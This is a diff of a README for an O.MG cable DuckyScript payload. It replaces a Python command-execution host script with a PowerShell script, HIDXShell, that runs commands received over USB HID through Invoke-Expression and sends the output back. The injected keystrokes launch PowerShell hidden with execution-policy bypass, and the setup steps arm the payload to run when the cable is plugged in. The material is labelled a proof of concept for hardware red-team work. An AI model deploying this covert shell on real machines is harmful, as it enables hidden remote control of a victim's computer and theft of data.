@@ -125,406 +125,212 @@ DELAY 2000
 ENTER
 DELAY 1000
 GUI r
-STRING cmd
-DELAY 1000
-ENTER
-DELAY 2000
-STRINGLN python3 %USERPROFILE%\#VAR1
+DELAY 500
+STRINGLN powershell -WindowStyle hidden -w hidden -ep bypass -command "ipmo $env:USERPROFILE\HIDXShell.ps1; HIDXShell; sleep"
 END_FUNCTION
 
 DELAY 2000
-WIN_WRITEFILE(stealthlink-host-universal.py)
+WIN_WRITEFILE(win-hidxshell.ps1)
 STRINGLN_BLOCK
-# NOTE: This is a POC only
-# mischief gadgets, wasabi 2023
-# This is a POC
-# X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*
-##### 
-##### NOTE: THIS REQUIRES pyusb and libusb (either via pip3 install libusb_package or libusb1.0 library on your system)
-#####
+<#
+win-hidshell.ps1
+Authors:  Wasabi (@spiceywasabi), Ø1phor1³(@01p8or13)
+Acknowledgements: rogandawes
+Required Dependencies: Activated HIDX on OMG Elite device
+#>
 
-import os
-import sys
-import string
-import select
-import pkgutil
-import usb.core as uc
-import usb.util as uu
-import importlib
-import argparse
+function HIDXShell {
+<#
+.DESCRIPTION
+This powershell script is a PoC for a bidirectional, shell-like connection between a host and an O.MG Elite device.
+Best usage with listener: https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/python/universal-hidxcli.py
+This is a POC
+X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*
 
-from datetime import datetime
+.PARAMETER VendorID
+Defining vendor ID of the device. (Default: D3C0)
 
-# CHANGE THESE TO YOUR CABLES VID AND PID
+.PARAMETER ProductID
+Defining product ID of the device. (Default: D34D)
 
-from pprint import pprint
+.PARAMETER Verbose
+Display more information about received and executed commands
 
-class HIDX():
-    def __init__(self,vid=None,pid=None,debug=False,sbuff=8,rbuff=8):
-        # device information and endpoints
-        self.vid = None
-        self.pid = None
-        self.int = None
-        self.dev = None
-        self.dev_backend = None
-        self.reattach = False
-        self.cfg = None
-        self.debug = debug
-        # set sizes
-        self.read_buff_size = rbuff
-        self.write_buff_size = sbuff
-        # code handlers for errors and messages
-        self.send_buff = []
-        self.recv_buff = []
-        self.read_errors = 0
-        self.write_errors = 0
-        # start things if we need...
-        if vid and pid:
-            setup = self.setup_dev(vid=vid,pid=pid)
-            self.vid = vid
-            self.pid = pid
-            if self.debug:
-                self.find_devs()
-            if not setup:
-                print("Failed to initalize.")
-                sys.exit(1)         
-        else:
-            print("No VID or PID Provided")
-            self.find_devs()
-            
-        
-    def display_dev(self,vid=None,pid=None):
-        if not vid and not pid:
-            hvid = hex(self.vid)
-            hpid = hex(self.pid)
-        else:
-            hvid = hex(vid)
-            hpid = hex(pid)
-        return f"VendorID={hvid} ({vid}), ProductID={hpid} ({pid}). [R:{self.read_buff_size}/S:{self.write_buff_size}]"
+.EXAMPLE
+HIDXShell usage with defined device: 
+HIDXShell -VendorID D3C0 -ProductID D34D
 
+.LINK
+https://github.com/0iphor13
+https://github.com/spiceywasabi
+https://github.com/rogandawes
 
-    def do_cmd(self,cmd):
-      debug_send = False
-      if debug_send:
-         print(f"CMD = {cmd}")
-         dt = datetime.now().strftime("%M:%S.%f")
-         user_input = f"HST {dt}\n"
-         return user_input
-      else:
-         c = os.popen(cmd)
-         r = c.read()
-      return r
-    
-    def find_devs(self):
-        dev = None
-        try:
-            dev = uc.find(find_all=True)
-            self.dev_backend = "pyusb"
-        except uc.NoBackendError:
-            if pkgutil.find_loader('libusb_package'):
-                libusb_package = importlib.import_module('libusb_package')
-                self.dev_backend = "libusb_package"
-                dev = libusb_package.find(find_all=True)
-            else:
-                print("No suitable backend was found. Attempted to use libusb (pyusb) and libusb_package+pyusb. ")
-                return False
-        if dev:
-            print("Detecting Available USB Devices:")
-            for cfg in dev:
-                print('\tUSB Device Found: VendorID=' + hex(cfg.idVendor) + ' & ProductID=' + hex(cfg.idProduct) + '\n')
-            print("\n")
-        else:
-            print("Unable to enumerate available USB Devices. Likely permissions issues!")
-    
-    def setup_dev(self,vid,pid):
-        dev = None
-        dev_id = self.display_dev(vid,pid)
-        if self.debug:
-            print(f"Attempting to find Device: {dev_id}")
-        try:
-            dev = uc.find(idVendor=vid, idProduct=pid)
-            pprint(dev)
-            self.dev_backend = "pyusb"
-            if self.debug:
-                print("Using pyusb+libusb")
-        except uc.NoBackendError:
-            if pkgutil.find_loader('libusb_package'):
-                libusb_package = importlib.import_module('libusb_package')
-                self.dev_backend = "libusb_package"
-                dev = libusb_package.find(idVendor=vid, idProduct=pid)
-                if self.debug:
-                    print("Using pyusb+lisbusb_package")
-            else:
-                print("No suitable backend was found. Attempted to use libusb (pyusb) and libusb_package+pyusb. ")
-                return False
-        if not dev:
-            print(f"Could not find device: {dev_id}")
-            return False
-        self.reattach = False
-        try:
-            if hasattr(dev,"is_kernel_driver_active") and dev.is_kernel_driver_active(2):
-                self.reattach = True
-                dev.detach_kernel_driver(2)
-        except NotImplementedError:
-            pass
-        self.cfg = dev.get_active_configuration()
-        self.int = self.cfg.interfaces()[2]
-        self.dev = dev
-        print(f"Found and Connecting to Device: {dev_id}")
-        return True
+#Credits to Rogan for idea of filehandle and device identification
+#>
 
-    def pad_input(self,input_str, left_pad=False, right_pad=False, chunk_size = 8):
-        if left_pad and right_pad:
-            raise Exception("Cannot add padding on both the left and right side!")
-        # default to right pad
-        if not left_pad and not right_pad:
-            right_pad = True
-        padding_length = (chunk_size - (len(input_str) % chunk_size)) % chunk_size
-        padded_str = None
-        if isinstance(input_str, bytes):
-            input_str = self.decode_msg(input_str)
-        if right_pad:
-            padded_str = input_str + ' ' * padding_length    
-        if left_pad:
-            padded_str = ' ' * padding_length + input_str
-        return padded_str
+    [cmdletbinding()]
+    param(
+    [Parameter(Position = 1)]
+            [ValidateNotNullOrEmpty()]
+            [String]
+            $VendorID = "D3C0", #Default value
 
-    def split_output(self,message,chunk_size=8):
-        chunks = []
-        for i in range(0,len(message),chunk_size):
-            raw_message = message[i:i+chunk_size]
-            padded_message = self.pad_input(raw_message,right_pad=True)
-            chunks.append(padded_message)
-        return chunks
-    
+        [Parameter(Position = 2)]
+            [ValidateNotNullOrEmpty()]
+            [String]
+            $ProductID = "D34D" # Default value
+            )
 
-    def write(self,msg=None, buffer_limit=8):
-        endpoint = self.int.endpoints()[1]
-        error = False
-        start_buffer_size = len(self.send_buff)
-        write_bytes = 0
-        if msg:
-            self.send_buff=self.send_buff+self.split_output(bytes(msg,'utf-8'),chunk_size=buffer_limit)
-        if self.debug:
-           print(f"Msg:{msg} = {self.send_buff}")
-        if len(self.send_buff)>0:
-            try:
-                part = b""
-                if len(self.send_buff)>0:
-                    part = self.send_buff.pop(0)
-                endpoint.write(part)
-                write_bytes = len(part)
-                end_buffer_size = len(self.send_buff)
-                if self.debug:
-                   print(f"Write Buffer: ob:{start_buffer_size},wb:{write_bytes},eb:{end_buffer_size}")
-            except Exception as e:
-                print(f"Error in write, {e}")
-                error = True
-        return error, write_bytes
+    #Defining OMG device
+    $OMG = $VendorID +"&PID_" + $ProductID
 
+    $tries = 0 
+    $ErrorActionPreference="Stop"
 
-    def _read(self, buffer_limit=8,report_size=8,timeout=200):
-        endpoint = self.int.endpoints()[0]
-        res = None
-        error = False
-        raw_message = b""
-        recv_packets = 0
-        recv_bytes = 0
-        try:
-            remainder = buffer_limit+report_size*2
-            while (remainder > report_size):
-                if self.debug:
-                    print("In _read loop...")
-                remainder -= report_size
-                rawdata = bytes(self.dev.read(endpoint.bEndpointAddress, report_size, timeout)).rstrip(b"\x00")
-                procdata = b""
-                for _r in rawdata:
-                    if 32 <= _r <= 126 or _r in [10]:
-                        procdata+=chr(_r).encode()
-                raw_message+=procdata
-                #print(f"{remainder}/{report_size} = {procdata}")
-                recv_packets += 1
-                recv_bytes += len(rawdata)
-        except uc.USBTimeoutError:
-            pass
-        except uc.USBError:
-            print("Lost device, must attempt to reconnect.")
-            #self.reattach=True
-            #self.setup_dev(self.vid,self.pid)
-            error = True
-            pass # for now so we just time out eventually
-        # do a decode
-        if recv_packets>0:
-            data_str = ""
-            for c in raw_message:
-                data_str += chr(c)
-            res = data_str
-        else:
-            pass
+    #Creating filehandle
+    function CreateBinding(){
+        try { 
+                Add-Type -TypeDefinition @"
+using System;
+using System.IO;
+using Microsoft.Win32.SafeHandles;
+using System.Runtime.InteropServices;
+namespace omg {
+    public class hidx {
+        [DllImport("kernel32.dll", CharSet = CharSet.Auto, SetLastError = true)]
+        public static extern SafeFileHandle CreateFile(String fn, UInt32 da, Int32 sm, IntPtr sa, Int32 cd, uint fa, IntPtr tf);
 
-        return error, recv_packets, recv_bytes, res
-        
-    def read(self, retries=1):
-        raw_message = b""
-        empty_message = 0
-        error = False
-        recv_bytes=0
-        recv_packet=0
-        while retries>0:
-            if self.debug:
-                print("In read loop...")
-            try:
-                error, recv_packet, recv_byte, raw_data = self._read(
-                    buffer_limit=(self.read_buff_size*4),
-                    report_size=self.read_buff_size
-                )
-                recv_bytes+=recv_byte
-                recv_packet+=recv_packet
-                if error:
-                    print("! Error detected in read()")
-                    return raw_message
-                if recv_byte == 0:
-                    retries-=1
-                else:
-                    print("Test Byte")
-                    raw_message+=bytes(raw_data,'utf-8')
+        public static FileStream open(string fn) {
+            return new FileStream(CreateFile(fn, 0XC0000000U, 3, IntPtr.Zero, 3, 0x40000000, IntPtr.Zero), FileAccess.ReadWrite, 3, true);
+        }
+    }
+}
+"@
+                Write-Host -ForegroundColor Yellow "[?]Adding Binding..."
+                } 
+                catch {
+                    Write-Host -ForegroundColor red "[!]Error:Cannot load Binding..."
+                }
+        }
+
+    function Get-OMGDevice(){
+        #Identify OMG device
+        $devs = gwmi Win32_USBControllerDevice
+        write-host -ForegroundColor Yellow "[?]Searching for O.MG Device..."
+        $devicestring=$null
+        foreach ($dev in $devs) {
+            $wmidev = [wmi]$dev.Dependent
+            if ($wmidev.GetPropertyValue('DeviceID') -match ($OMG) -and ($null -eq $wmidev.GetPropertyValue('Service'))) {
+                $devicestring = ([char]92+[char]92+'?'+[char]92 + $wmidev.GetPropertyValue('DeviceID').ToString().Replace([char]92,[char]35) + [char]35+'{4d1e55b2-f16f-11cf-88cb-001111000030}')
+            }
+        }
+        return $devicestring
+    }
+
+    $loop=$true
+    CreateBinding
+    while ($loop) {
+        try {
+                #Find O.MG device
+                $devicestring = Get-OMGDevice
+                #Verify device - error checking
+                if($null -eq $devicestring){
+                    $loop=$false
+                    Write-Host -ForegroundColor red "[!]Error: No O.MG Device not found! Check VID/PID"
+                    $loop=$false
                     break
-            except:
-                error=True
-                retries-=1
-        if self.debug:
-            print("debug: listening for data")
-        return error, recv_packet, recv_bytes, raw_message
+                }
+                #Verify device - open device
+                Write-Host -ForegroundColor Green "[+]Identified O.MG Device: ${devicestring}"
+                $filehandle = [omg.hidx]::open($devicestring)
+                #Verify filehandle 
+                if($null -eq $filehandle){
+                    $loop=$false
+                    Write-Host -ForegroundColor red "[!]Error: Filehandle is empty"
+                    break
+                }
+                $in = ""
+                Do {
+                    Write-Host -ForegroundColor Green "[+]Ready to receive commands..."
+                    echo $filehandle.Length
+                    echo $filehandle.BytesToRead
+                    $byte = [byte[]]::new(10)
+                    #Read bytes from omg
+                    $bytes = New-Object Byte[] (65)
+                    $filehandle.Read($bytes, 0, 65) | Out-Null
+                    #Split and display received command
+                    foreach ($byte in $bytes) {
+                        $input_raw = [System.Convert]::ToChar($byte)
+                        if (($input_raw -ge 32 -and $input_raw -le 126) -or $input_raw -eq 10) {
+                            $in = "${in}${input_raw}"
+                            #If using verbose, display split commands
+                            if ($VerbosePreference -eq 'Continue') {
+                            Write-Host "Command Parts: ${byte} / $in"
+                            }
 
-    def setWriteBuffSize(self,size):
-        self.write_buff_size = size
-        return size
-    
-    def setReadBuffSize(self,size):
-        self.read_buff_size = size
-        return size    
+                        }
+                    }
+                } While (!$in.Contains("`n")) #Execute on new-line
+                Try {
+                    if ($VerbosePreference -eq 'Continue') {
+                        Write-Host -ForegroundColor Green "[+]Executed command: $in"
+                        $in | Format-Hex
+                    }
+                    $output = Invoke-Expression $in|Out-String
+                } Catch {
+                    $output = Echo "[!]Error: The command was not recognized as the name of a cmdlet, a function, a script file or an executable program."|Out-String #Error message send to receiver
+                    Write-Host -ForegroundColor red "[!]Error: Unable to run received command" #Error message in console
+                }
+                #Convert output to bytes
+                $outputBytes = [System.Text.Encoding]::ASCII.GetBytes($output)
+                $outputLength = $outputBytes.Length
+                #Send output bytes to omg
+                $outputChunkSize = 8 # Kept at 8 for best experience
+                $outputChunkNr = [Math]::Ceiling($outputLength / $outputChunkSize)
 
-    def decode_msg(self,data):
-        content = None
-        try:
-            content = data.decode('utf-8')
-        except UnicodeDecodeError:
-            content = data.decode('latin-1')
-        return content 
+                if ($VerbosePreference -eq 'Continue') {
+                    Write-Host -ForegroundColor green "[+]Output of $($outputLength) bytes ready to send in $($outputChunkNr) packets."
+                }
 
-    def start(self,max_errors=5):
-        iter = 1
-        clear_errcnt = 0 
-        while self.write_errors < max_errors and self.read_errors < max_errors:
-            result = None
-            read_error, recv_packet, recv_bytes, raw_message = self.read()
-            
-            if self.debug:
-                print("In main loop...")
-            
-            if read_error:
-                self.read_errors+=1
-            else:
-                if recv_bytes > 0 and len(raw_message)>1:
-                    commands = raw_message.decode("utf-8").rstrip().replace("\\n","\n").split("\n")
-                    for command in commands:
-                        if self.debug:
-                            print("In command loop...")
-                        result = None
-                        cleaned_command = command.rstrip().replace("\n","").replace("\r","").rstrip().strip()
-                        if self.debug:
-                            print(f"RECV: '{cleaned_command}'\n")
-                        try:
-                            result = self.do_cmd(cleaned_command)
-                        except Exception as e:
-                            print(f"error! {e}")
-                        if result and self.debug:
-                            print("Got new data!")
-                        if result:
-                            result = result + "\x07\x17\x00\x00"
-                        write_error,send_bytes = self.write(result,self.write_buff_size)
-                        if write_error:
-                            self.write_errors+=1
-            result=None
-            write_error,send_bytes = self.write(result,self.write_buff_size)
-            if write_error:
-                self.write_errors+=1      
-            iter += 1
-            if (clear_errcnt > 24):
-                self.read_errors = 0
-                self.write_errors = 0
-    
-    def send(self,message,max_errors=5):
-        iter = 1
-        clear_errcnt = 0 
-        write_error,send_bytes = self.write(message,self.write_buff_size)
-        self.write_errors =+ 1
-        if self.debug:
-            print("Sending message: %d" % len(message))
-        while len(self.send_buff)>0 and (self.write_errors < max_errors and self.read_errors < max_errors):
-            result = message
-            write_error,send_bytes = self.write(None,self.write_buff_size)
-            if write_error:
-                self.write_errors+=1      
-            iter += 1
-            if (clear_errcnt > 24):
-                self.read_errors = 0
-                self.write_errors = 0
-        if self.write_errors>2:
-            print(f"Send incomplete. Total errored packets: {self.write_errors}")
-        else:
-            print("Send Complete")
+                $messageSendTime = Get-Date
+                for ($i = 0; $i -lt $outputChunkNr; $i++) {
+                    $outputBytesToSend = New-Object Byte[] (65)
+                    $outputStart = $i * $outputChunkSize
+                    $outputEnd = [Math]::Min(($i + 1) * $outputChunkSize, $outputLength)
+                    $outputChunkLen = $outputEnd - $outputStart
+                    [System.Buffer]::BlockCopy($outputBytes, $outputStart, $outputBytesToSend, 1, $outputChunkLen) # Copy the chunk to the packet
+                    if ($VerbosePreference -eq 'Continue') {
+                        $currentTime = Get-Date
+                        $timeDifference = $currentTime - $messageSendTime
+                        Write-Host -ForegroundColor yellow "[?]Message ready to send after $($timeDifference)..."
+                        $messageSendTime=$currentTime
+                        $outputBytesToSend | Format-Hex
+                    }
+                    $filehandle.Write($outputBytesToSend, 0, 65)
 
-if __name__ == "__main__":
+                }
 
-    def clean_id(inmsg):
-        hexstr = "0x"+str(inmsg).lower().replace("0x","")
-        return int(hexstr,16)
-    
-
-    def read_stdin():
-        content = None
-        # to work around certain windows errors that may pop up
-        try:
-            if not sys.stdin.isatty():
-                data = sys.stdin.buffer.read().strip()
-                if data:
-                    try:
-                        # Try decoding using 'utf-8'
-                        content = data.decode('utf-8')
-                    except UnicodeDecodeError:
-                        # If 'utf-8' decoding fails, try 'latin-1'
-                        content = data.decode('latin-1')
-        except:
-            pass
-        return content  
-        
-    parser = argparse.ArgumentParser(description="HIDUniversal Tool")
-
-    parser.add_argument("--vid", type=str, default="0xd3c0", help="Specify vid parameter")
-    parser.add_argument("--pid", type=str, default="0xd34d", help="Specify pid parameter")
-    parser.add_argument("--debug", action="store_true", help="Enable debug mode")
-    parser.add_argument("--readbuff", type=int, help="Specify read buffer size",default=8)
-    parser.add_argument("--sendbuff", type=int, help="Specify send buffer size",default=8)
-
-    args = parser.parse_args()
-    debug = False
-    if args.debug:
-        debug=True
-        print("Starting Up...")
-    
-    hdx = HIDX(vid=clean_id(args.vid),pid=clean_id(args.pid),rbuff=int(args.readbuff),debug=debug,sbuff=int(args.sendbuff))
-    stdin_data = read_stdin()
-    if stdin_data:
-        if debug:
-           print("In STDIN Mode")
-        hdx.send(stdin_data)
-    else:
-        if debug:
-            print("In Interactive Shell Mode")
-        hdx.start()
+            $filehandle.Close()
+        }
+        catch {
+            if ($VerbosePreference -eq 'Continue') {
+                Write-Host -ForegroundColor red "[!]Error occurred, ${tries} remain"
+            }
+            echo $Error
+            if($tries -le 0){
+                Write-Host -ForegroundColor red "[!]Fatal error, tries exhausted must stop"
+                $loop=$false
+                $filehandle.Close()
+                break
+            } else {
+                $tries = $tries - 1
+            }
+        }
+    }
+}
 END_STRINGLN
-WIN_SAVEANDSTARTCMD(stealthlink-host-universal.py)
+WIN_SAVEANDSTARTCMD(win-hidxshell.ps1)
+
 ```
 
 
@@ -533,7 +339,7 @@ WIN_SAVEANDSTARTCMD(stealthlink-host-universal.py)
 - Copy the payload from the above section "DuckyScript Ready Payload" into the O.MG Device's Payload tab.
 - Click the  `File Menu` in the bottom left of the Payload editor and select from the dropdown `payload1`. 
 - Click `Save`
-- Once saved toggle the `Run This Payload At Boot` toggle to enable it to run when the cable is plugged in.  
+- Once saved toggle the "Run This Payload At Boot` toggle to enable it to run when the cable is plugged in.  
 ## 5. Preparing the Host
 
 - On the target host open up PowerShell as Administrator 
